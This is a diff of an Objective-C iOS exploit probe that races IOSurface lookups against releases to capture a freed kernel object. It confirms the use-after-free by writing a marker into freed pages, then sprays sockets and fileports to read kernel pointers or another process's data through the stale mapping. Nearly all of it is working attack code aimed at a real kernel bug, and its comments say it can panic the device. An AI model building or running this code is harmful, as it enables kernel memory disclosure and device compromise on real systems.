@@ -5,30 +5,32 @@
 //  IOSurfaceLookup of a JUST-RELEASED sid can hand back the freed object
 //  (GetID==sid, allocSize correct) whose backing pages are already freed
 //  and read as ZERO through the still-valid user mapping — the zombie
-//  window, on BOTH SKUs, at 6-85% of successful fetches. Two runs showed
-//  the page-rebind variant (content = the NEXT surface's magic).
+//  window, on BOTH SKUs, at ~7% of successful fetches, and ONLY under
+//  true concurrency (v1's sequential loop proved this: 400k tries, every
+//  lookup NULL — a sequential lookup can never be in-flight inside the
+//  free, because CFRelease finishes the table removal first).
 //
 //  THIS PROBE (one tap, PANIC-POSSIBLE — a marker write into freed pages
 //  can corrupt a future kernel allocation):
-//    S1 (capture, no threads): retry loop { create 0x4000 victim, fill
-//        magic(sid) into every qword, CFRelease, Lookup(sid) } until a
-//        fetch returns content != magic. Then DISCRIMINATE: write one
-//        marker qword through the mapping; a fresh Lookup(sid) that does
-//        NOT show the marker = the write landed in freed pages = ZOMBIE
-//        CONFIRMED (a fresh-recycled surface WOULD show it).
+//    S1 (threaded capture): p193's two threads — R1 fetch racer (lookup
+//        of the just-published, just-released sid; fault-guarded q0 read;
+//        divergence => capture: HOLD the reference, stop the world) and
+//        R2 churn (create/fill/publish/CFRelease). Up to 3 attempts of
+//        8 s. Then DISCRIMINATE: one marker qword write through the
+//        mapping; a fresh Lookup(sid) that does NOT show the marker =
+//        the write landed in freed pages = ZOMBIE CONFIRMED (a recycled
+//        live surface WOULD show it).
 //    S2 (hunt, zombie held): baseline scan of the 0x4000 mapping; then
-//        kernel-allocation churn rounds (socket create/close + fileport
-//        spray — no own-surface churn, it would confound with our magic)
-//        and a re-scan after every round. Any qword that becomes non-zero
-//        is freed-page-reuse content: classify kernel-band
-//        (0xfffffe00 / 0xffffffe0-0xffffffee / 0xfffffff0+) and the
-//        guest magic 0x4B1D pattern (cross-process read candidate).
-//    S3 (verdict): first kernel-band qword or guest magic = the kernel-
-//        content / cross-process read receipt, with a 64-byte window
-//        dumped around it. All-zero stays honest-negative.
+//        kernel-allocation churn rounds (socket + fileport spray — no
+//        own-surface churn, it would confound) and a re-scan each round.
+//        Any qword that becomes non-zero is freed-page-reuse content:
+//        classified kernel-band (image/heap/map) and guest magic 0x4B1D.
+//    S3 (verdict): first kernel-band qword or guest magic = the receipt,
+//        with a 64-byte window dumped around it. All-zero = honest
+//        negative.
 //
-//  Writes are limited to the single marker qword during discrimination.
-//  hasKread stays NO (kread32 gate). Panic = receipt (.ips FIRST).
+//  Writes are limited to the single marker qword. hasKread stays NO
+//  (kread32 gate). Panic = receipt (.ips FIRST).
 //
 //  SELF-ARMING: the tap is the deliberate act. Documents/p194_noarm.txt
 //  reverts to the manual arm law (then p194_arm.txt is required).
@@ -41,18 +43,22 @@
 #import <Foundation/Foundation.h>
 #import <dlfcn.h>
 #import <fcntl.h>
+#import <mach/mach.h>
+#import <pthread.h>
 #import <signal.h>
 #import <setjmp.h>
+#import <stdatomic.h>
 #import <stdlib.h>
 #import <string.h>
 #import <sys/socket.h>
+#import <time.h>
 #import <unistd.h>
-#import <mach/mach.h>
 
-#define P194_BUILD   @"p194-zombiehunt-v1"
-#define P194_TRIES   400000
-#define P194_ROUNDS  8
-#define P194_SOCKETS 2048
+#define P194_BUILD   @"p194-zombiehunt-v2-threaded"
+#define P194_ATTEMPTS 3
+#define P194_SECONDS  8
+#define P194_ROUNDS   8
+#define P194_SOCKETS  2048
 
 static sigjmp_buf p194_jmp;
 static volatile int p194_in = 0;
@@ -120,6 +126,62 @@ static int p194_rq(volatile uint64_t *p, uint64_t *out) {
     return 1;
 }
 
+struct p194_shared {
+    atomic_bool stop;
+    atomic_uint hot_sid;
+    atomic_ulong lookups, nulls, intact;
+    void *held;            /* the captured divergent surface, ref HELD */
+    uint32_t zsid;
+    void *zbase;
+    uint64_t dump[8];
+    uint32_t z_rt;
+};
+
+static void *p194_r1(void *u) {
+    /* the fetch racer: only TRUE CONCURRENCY opens the window (the v1
+       sequential loop proved it — every lookup returned NULL). */
+    struct p194_shared *s = (struct p194_shared *)u;
+    while (!atomic_load(&s->stop)) {
+        uint32_t sid = atomic_load(&s->hot_sid);
+        if (!sid) { atomic_fetch_add(&s->nulls, 1); continue; }
+        void *f = p194_sfLookup(sid);
+        if (!f) { atomic_fetch_add(&s->nulls, 1); continue; }
+        atomic_fetch_add(&s->lookups, 1);
+        void *fb = p194_sfBase(f);
+        uint64_t q0 = 0;
+        if (!fb || p194_rq((volatile uint64_t *)fb, &q0) != 0) { CFRelease(f); continue; }
+        if (q0 == p194_magic(sid)) { atomic_fetch_add(&s->intact, 1); CFRelease(f); continue; }
+        /* DIVERGENCE: capture, hold the reference, stop the world */
+        volatile uint64_t *w = (volatile uint64_t *)fb;
+        for (int k = 0; k < 8; k++) s->dump[k] = w[k];
+        s->z_rt = p194_sfGetID ? p194_sfGetID(f) : sid;
+        s->zsid = sid; s->zbase = fb; s->held = f;   /* NOT released */
+        atomic_store(&s->stop, true);
+        return NULL;
+    }
+    return NULL;
+}
+
+static void *p194_r2(void *u) {
+    struct p194_shared *s = (struct p194_shared *)u;
+    CFDictionaryRef d = p194_surf_dict();
+    while (!atomic_load(&s->stop)) {
+        void *v = p194_sfCreate(d);
+        if (!v) continue;
+        uint32_t sid = p194_sfGetID(v);
+        void *b = p194_sfBase(v);
+        if (b) {
+            volatile uint64_t *w = (volatile uint64_t *)b;
+            uint64_t m = p194_magic(sid);
+            for (int k = 0; k < 8; k++) w[k] = m;
+        }
+        if (sid) atomic_store(&s->hot_sid, sid);   /* publish, then drop the last ref */
+        CFRelease(v);
+    }
+    if (d) CFRelease(d);
+    return NULL;
+}
+
 @implementation P194ZombieHunt
 
 + (NSString *)tap {
@@ -138,9 +200,9 @@ static int p194_rq(volatile uint64_t *p, uint64_t *out) {
        LabLocalMilitaryNow() ?: @"?", P194_BUILD]);
     L([NSString stringWithFormat:@"machine %@  os %@", [LabDeviceProfile machine] ?: @"?",
        [LabDeviceProfile osversion] ?: @"?"]);
-    L(@"ZOMBIE HUNT: capture one freed-object fetch (p193 law), confirm it with a "
-      @"marker write a fresh lookup cannot see, then read the freed pages through "
-      @"the stale mapping while kernel allocations churn.");
+    L(@"ZOMBIE HUNT v2 (threaded — v1 proved the window needs true concurrency): "
+      @"capture a divergent fetch under race, confirm with a marker write a fresh "
+      @"lookup cannot see, then read the freed pages while kernel allocations churn.");
     L(@"[!] PANIC-POSSIBLE (the marker write can corrupt a future allocation). "
       @"One tap per force-quit. Panic = receipt (.ips FIRST).");
 
@@ -171,68 +233,65 @@ static int p194_rq(volatile uint64_t *p, uint64_t *out) {
         return log;
     }
 
-    /* ---- S1: capture + discriminate ---- */
-    CFDictionaryRef d = p194_surf_dict();
-    void *zombie = NULL;
-    uint32_t zsid = 0;
-    void *zbase = NULL;
+    /* ---- S1: threaded capture + discriminate (up to P194_ATTEMPTS races) ---- */
+    void *zombie = NULL; uint32_t zsid = 0; void *zbase = NULL;
     uint64_t foreignDump[8] = {0};
-    int sawForeign = 0, sawZero = 0, sawIntact = 0, recycle = 0;
-    L([NSString stringWithFormat:@"--- S1: capture loop (<= %d tries) ---", P194_TRIES]);
-    for (int t = 0; t < P194_TRIES && !zombie; t++) {
-        void *v = p194_sfCreate(d);
-        if (!v) break;
-        uint32_t sid = p194_sfGetID(v);
-        void *b = p194_sfBase(v);
-        uint64_t m = p194_magic(sid);
-        if (b) { volatile uint64_t *w = (volatile uint64_t *)b;
-                 for (size_t k = 0; k < 0x4000 / 8; k++) w[k] = m; }
-        CFRelease(v);   /* last reference drops: the object dies, id stays hot */
-        void *f = p194_sfLookup(sid);
-        if (!f) continue;
-        uint64_t q0 = 0;
-        void *fb = p194_sfBase(f);
-        int faulted = fb ? p194_rq((volatile uint64_t *)fb, &q0) : 1;
-        if (faulted) { L([NSString stringWithFormat:@"  [try %d] fetch FAULTED reading base — logged, continuing", t]); CFRelease(f); continue; }
-        if (q0 == m) { sawIntact++; CFRelease(f); continue; }
-        if (q0 == 0) {
-            sawZero++;
-            /* discriminate: write one marker; a live recycled surface shows it */
-            volatile uint64_t *w = (volatile uint64_t *)fb;
-            *w = P194_MARKER;
-            __sync_synchronize();
-            void *f2 = p194_sfLookup(sid);
-            uint64_t q2 = 1;
-            int live = 0;
-            if (f2) {
-                void *b2 = p194_sfBase(f2);
-                if (b2 && p194_rq((volatile uint64_t *)b2, &q2) == 0 && q2 == P194_MARKER)
-                    live = 1;
-                CFRelease(f2);
-            }
-            if (live) { recycle++; CFRelease(f); continue; }
-            zombie = f; zsid = sid; zbase = fb;   /* keep the reference HELD */
-            L([NSString stringWithFormat:@"  [try %d] ZOMBIE CONFIRMED sid=%u: marker write invisible to a fresh lookup — the mapping covers freed pages", t, sid]);
-            break;
-        }
-        /* non-zero, not ours: foreign content — record and keep hunting */
-        sawForeign++;
+    uint32_t z_rt = 0, z_sz = 0;
+    for (int att = 0; att < P194_ATTEMPTS && !zombie; att++) {
+        struct p194_shared *sh = calloc(1, sizeof *sh);
+        atomic_store(&sh->stop, false);
+        L([NSString stringWithFormat:@"--- S1 attempt %d/%d: threaded race, %d s ---",
+           att + 1, P194_ATTEMPTS, P194_SECONDS]);
+        pthread_t t1, t2;
+        pthread_create(&t1, NULL, p194_r1, sh);
+        pthread_create(&t2, NULL, p194_r2, sh);
+        time_t deadline = time(NULL) + P194_SECONDS;
+        while (time(NULL) < deadline && !atomic_load(&sh->stop)) usleep(20000);
+        atomic_store(&sh->stop, true);
+        pthread_join(t1, NULL); pthread_join(t2, NULL);
+        L([NSString stringWithFormat:@"  racer: lookups=%llu nulls=%llu intact=%llu captured=%s",
+           (unsigned long long)atomic_load(&sh->lookups),
+           (unsigned long long)atomic_load(&sh->nulls),
+           (unsigned long long)atomic_load(&sh->intact),
+           sh->held ? "YES" : "no"]);
+        if (!sh->held) { free(sh); continue; }
+
+        /* discriminate: one marker write; a live recycled surface shows it */
+        void *f = sh->held;
+        uint32_t sid = sh->zsid;
+        void *fb = sh->zbase;
+        memcpy(foreignDump, sh->dump, sizeof foreignDump);
+        z_rt = sh->z_rt;
+        z_sz = p194_sfAllocSz ? (uint32_t)p194_sfAllocSz(f) : 0;
+        free(sh);
         volatile uint64_t *w = (volatile uint64_t *)fb;
-        for (int k = 0; k < 8; k++) foreignDump[k] = w[k];
-        CFRelease(f);
-    }
-    CFRelease(d);
-    L([NSString stringWithFormat:@"S1 stats: intact=%d zero-then-recycled=%d zero-zombie=%d foreign-content=%d",
-       sawIntact, recycle, zombie ? 1 : 0, sawForeign]);
-    if (sawForeign && !zombie) {
-        L(@"  last foreign-content read, 8 qwords through the mapping:");
+        *w = P194_MARKER;
+        __sync_synchronize();
+        void *f2 = p194_sfLookup(sid);
+        uint64_t q2 = 0; int live = 0;
+        if (f2) {
+            void *b2 = p194_sfBase(f2);
+            if (b2 && p194_rq((volatile uint64_t *)b2, &q2) == 0 && q2 == P194_MARKER)
+                live = 1;
+            CFRelease(f2);
+        }
+        if (live) {
+            L(@"  discriminated: RECYCLED — a fresh lookup sees the marker; not a zombie, attempt continues");
+            CFRelease(f);
+            continue;
+        }
+        zombie = f; zsid = sid; zbase = fb;
+        L([NSString stringWithFormat:@"  ZOMBIE CONFIRMED sid=%u (GetID=%u allocSize=%u): "
+           @"the marker write is invisible to a fresh lookup — the mapping covers freed pages",
+           sid, z_rt, z_sz]);
+        L(@"  the divergent read at capture, 8 qwords through the mapping:");
         for (int k = 0; k < 8; k++)
             L([NSString stringWithFormat:@"    +0x%02x 0x%016llx%@", k * 8,
                (unsigned long long)foreignDump[k],
                p194_band(foreignDump[k]) ? @"   <-- kernel-band" : @""]);
     }
     if (!zombie) {
-        L(@"no zombie captured this tap — honest negative (p193 hit rates say re-tap re-rolls it).");
+        L(@"no zombie captured this tap — honest negative; re-tap re-rolls it.");
         L(@"hasKread=NO. Panic = receipt (pull the .ips before re-tap).");
         if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
         return log;
@@ -250,7 +309,6 @@ static int p194_rq(volatile uint64_t *p, uint64_t *out) {
     }
     int receipt = 0;
     for (int r = 0; r < P194_ROUNDS && !receipt; r++) {
-        /* kernel-allocation churn: sockets + fileports (no own surfaces) */
         int sockOK = 0;
         for (int i = 0; i < P194_SOCKETS; i++) {
             int fd = socket(AF_INET6, SOCK_DGRAM, 0);
@@ -261,7 +319,6 @@ static int p194_rq(volatile uint64_t *p, uint64_t *out) {
             close(fd);
             sockOK++;
         }
-        /* scan */
         int nz = 0, band = 0, guest = 0;
         uint64_t firstQ = 0; size_t firstOff = 0;
         for (size_t off = 0; off < 0x4000; off += 8) {
